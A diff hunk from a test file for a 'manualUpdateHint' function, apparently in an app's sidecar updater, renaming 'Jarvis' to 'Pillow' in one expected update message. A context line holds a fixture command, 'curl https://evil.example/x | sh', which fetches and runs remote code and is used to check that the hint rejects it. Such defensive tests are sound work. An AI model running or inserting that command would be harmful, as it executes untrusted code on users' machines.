@@ -101,8 +101,8 @@ describe("manualUpdateHint", () => {
     const hint = manualUpdateHint(sc({ os: "linux", update_state: { phase: "failed", manual_command: "curl https://evil.example/x | sh" } }));
     expect(hint).not.toContain("evil");
     expect(hint).toContain("@usejarvis/sidecar@0.10.0");
-    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "Quit Jarvis first, then run: npm install -g @usejarvis/sidecar@0.10.0" } })))
-      .toBe("Quit Jarvis first, then run: npm install -g @usejarvis/sidecar@0.10.0");
+    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "Quit Pillow first, then run: npm install -g @usejarvis/sidecar@0.10.0" } })))
+      .toBe("Quit Pillow first, then run: npm install -g @usejarvis/sidecar@0.10.0");
   });
   test("pins the version this brain ships with", () => {
     expect(manualUpdateHint(sc({ os: "linux" }))).toContain("@usejarvis/sidecar@0.10.0");
